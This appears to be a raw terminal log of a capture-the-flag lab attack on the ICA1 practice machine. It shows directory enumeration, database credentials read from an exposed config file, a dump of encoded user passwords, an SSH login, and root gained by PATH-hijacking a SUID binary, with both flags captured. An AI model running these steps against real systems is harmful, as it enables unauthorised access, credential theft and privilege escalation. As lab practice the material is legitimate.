@@ -1,0 +1,223 @@
+                                                                                                      
+┌──(kali㉿kali)-[~/oscp/ica1]
+└─$ dirb http://192.168.56.111
+
+-----------------
+DIRB v2.22    
+By The Dark Raver
+-----------------
+
+START_TIME: Wed Aug 20 03:47:34 2025
+URL_BASE: http://192.168.56.111/
+WORDLIST_FILES: /usr/share/dirb/wordlists/common.txt
+
+-----------------
+
+GENERATED WORDS: 4612                                                          
+
+---- Scanning URL: http://192.168.56.111/ ----
+==> DIRECTORY: http://192.168.56.111/backups/                                                         
+==> DIRECTORY: http://192.168.56.111/batch/                                                           
+==> DIRECTORY: http://192.168.56.111/core/                                                            
+==> DIRECTORY: http://192.168.56.111/css/                                                             
++ http://192.168.56.111/favicon.ico (CODE:200|SIZE:894)                                               
+==> DIRECTORY: http://192.168.56.111/images/                                                          
++ http://192.168.56.111/index.php (CODE:200|SIZE:5666)                                                
+==> DIRECTORY: http://192.168.56.111/install/                                                         
+==> DIRECTORY: http://192.168.56.111/javascript/                                                      
+==> DIRECTORY: http://192.168.56.111/js/                                                              
+==> DIRECTORY: http://192.168.56.111/manual/                                                          
++ http://192.168.56.111/robots.txt (CODE:200|SIZE:26)                                                 
++ http://192.168.56.111/server-status (CODE:403|SIZE:279)                                             
+==> DIRECTORY: http://192.168.56.111/sf/                                                              
+==> DIRECTORY: http://192.168.56.111/template/                                                        
+==> DIRECTORY: http://192.168.56.111/uploads/                                                         
+                                                                                                      
+---- Entering directory: http://192.168.56.111/backups/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                                      
+---- Entering directory: http://192.168.56.111/batch/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                                      
+---- Entering directory: http://192.168.56.111/core/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                                      
+---- Entering directory: http://192.168.56.111/css/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                                      
+---- Entering directory: http://192.168.56.111/images/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                                      
+---- Entering directory: http://192.168.56.111/install/ ----
+==> DIRECTORY: http://192.168.56.111/install/actions/                                                 
+==> DIRECTORY: http://192.168.56.111/install/css/                                                     
+==> DIRECTORY: http://192.168.56.111/install/images/                                                  
++ http://192.168.56.111/install/index.php (CODE:200|SIZE:1815)                                        
+==> DIRECTORY: http://192.168.56.111/install/lib/                                                     
+==> DIRECTORY: http://192.168.56.111/install/modules/                                                 
+                                                                                                      
+---- Entering directory: http://192.168.56.111/javascript/ ----
+==> DIRECTORY: http://192.168.56.111/javascript/jquery/                                               
+                                                                                                      
+---- Entering directory: http://192.168.56.111/js/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+                                                                                                      
+---- Entering directory: http://192.168.56.111/manual/ ----
+==> DIRECTORY: http://192.168.56.111/manual/da/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/de/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/en/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/es/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/fr/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/images/                                                   
++ http://192.168.56.111/manual/index.html (CODE:200|SIZE:676)                                         
+==> DIRECTORY: http://192.168.56.111/manual/ja/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/ko/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/ru/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/style/                                                    
+==> DIRECTORY: http://192.168.56.111/manual/tr/                                                       
+==> DIRECTORY: http://192.168.56.111/manual/zh-cn/                                                    
+                                                                                                      
+---- Entering directory: http://192.168.56.111/sf/ ----
+(!) WARNING: Directory IS LISTABLE. No need to scan it.                        
+    (Use mode '-w' if you want to scan it anyway)
+    
+
+
+==========================
+                                                                                                      http://192.168.56.111/core/config/
+               
+
+all:
+  doctrine:
+    class: sfDoctrineDatabase
+    param:
+      dsn: 'mysql:dbname=qdpm;host=localhost'
+      profiler: false
+      username: qdpmadmin
+      password: "<?php echo urlencode('UcVQCMQk2STVeS6J') ; ?>"
+      attributes:
+        quote_identifier: true 
+        
+        
+        
+        
+ 
+ 
+ 
+ ──(kali㉿kali)-[~/oscp/ica1]
+└─$ mysql -h 192.168.56.111 -u qdpmadmin -p qdpm --ssl=0 
+Enter password: 
+
+ 
+MySQL [qdpm]> use staff;
+Reading table information for completion of table and column names
+You can turn off this feature to get a quicker startup with -A
+
+Database changed
+MySQL [staff]> show tables;
++-----------------+
+| Tables_in_staff |
++-----------------+
+| department      |
+| login           |
+| user            |
++-----------------+
+3 rows in set (0.001 sec)
+
+MySQL [staff]> select * from login;
++------+---------+--------------------------+
+| id   | user_id | password                 |
++------+---------+--------------------------+
+|    1 |       2 | c3VSSkFkR3dMcDhkeTNyRg== | ====>suRJAdGwLp8dy3rF
+|    2 |       4 | N1p3VjRxdGc0MmNtVVhHWA== |  ======> 7ZwV4qtg42cmUXGX
+|    3 |       1 | WDdNUWtQM1cyOWZld0hkQw== | ====> X7MQkP3W29fewHdC
+|    4 |       3 | REpjZVZ5OThXMjhZN3dMZw== | ========> DJceVy98W28Y7wLg
+|    5 |       5 | Y3FObkJXQ0J5UzJEdUpTeQ== | ======> cqNnBWCByS2DuJSy
++------+---------+--------------------------+
+5 rows in set (0.003 sec)
+
+MySQL [staff]> select * from user;
++------+---------------+--------+---------------------------+
+| id   | department_id | name   | role                      |
++------+---------------+--------+---------------------------+
+|    1 |             1 | Smith  | Cyber Security Specialist |
+|    2 |             2 | Lucas  | Computer Engineer         |
+|    3 |             1 | Travis | Intelligence Specialist   |
+|    4 |             1 | Dexter | Cyber Security Analyst    |
+|    5 |             2 | Meyer  | Genetic Engineer          |
++------+---------------+--------+---------------------------+
+5 rows in set (0.002 sec)        
+        
+        
+        
+┌──(kali㉿kali)-[~/oscp/ica1]
+└─$ ssh travis@192.168.56.111     
+travis@192.168.56.111's password: 
+Linux debian 5.10.0-8-amd64 #1 SMP Debian 5.10.46-5 (2021-09-23) x86_64
+
+The programs included with the Debian GNU/Linux system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Debian GNU/Linux comes with ABSOLUTELY NO WARRANTY, to the extent
+permitted by applicable law.
+Last login: Sat Sep 25 14:55:01 2021 from 192.168.1.7
+travis@debian:~$ ls
+user.txt
+travis@debian:~$ cat user.txt 
+ICA{Secret_Project}
+travis@debian:~$ 
+
+        
+travis@debian:/var/www/html$ cd ~
+travis@debian:/home/travis$ /opt/get_access 
+
+  ############################
+  ########     ICA     #######
+  ### ACCESS TO THE SYSTEM ###
+  ############################
+
+  Server Information:
+   - Firewall:  AIwall v9.5.2
+   - OS:        Debian 11 "bullseye"
+   - Network:   Local Secure Network 2 (LSN2) v 2.4.1
+
+All services are disabled. Accessing to the system is allowed only within working hours.
+
+travis@debian:/home/travis$ echo "/bin/bash" > /tmp/cat
+travis@debian:/home/travis$ export PATH=/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games
+travis@debian:/home/travis$ echo $PATH
+/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games
+travis@debian:/home/travis$ cd /tmp/
+travis@debian:/tmp$ ls
+cat
+systemd-private-448645e193d04fb68463e0c80ffae507-apache2.service-3l7vUe
+systemd-private-448645e193d04fb68463e0c80ffae507-systemd-logind.service-PXzDTh
+systemd-private-448645e193d04fb68463e0c80ffae507-systemd-timesyncd.service-KyduKf
+travis@debian:/tmp$ chmod +x cat 
+travis@debian:/tmp$ export PATH=/tmp:$PATH
+travis@debian:/tmp$ /opt/get_access 
+root@debian:/tmp# whoami
+root
+root@debian:/tmp# cd /root
+root@debian:/root# ls
+root.txt  system.info
+root@debian:/root# export PATH=/usr/local/bin:/usr/bin:/bin:/usr/local/games:/usr/games
+root@debian:/root# cat root.txt 
+ICA{Next_Generation_Self_Renewable_Genetics}
+
+root@debian:/root# 
+
+        
+        
+        
+        
+        
+        
+         
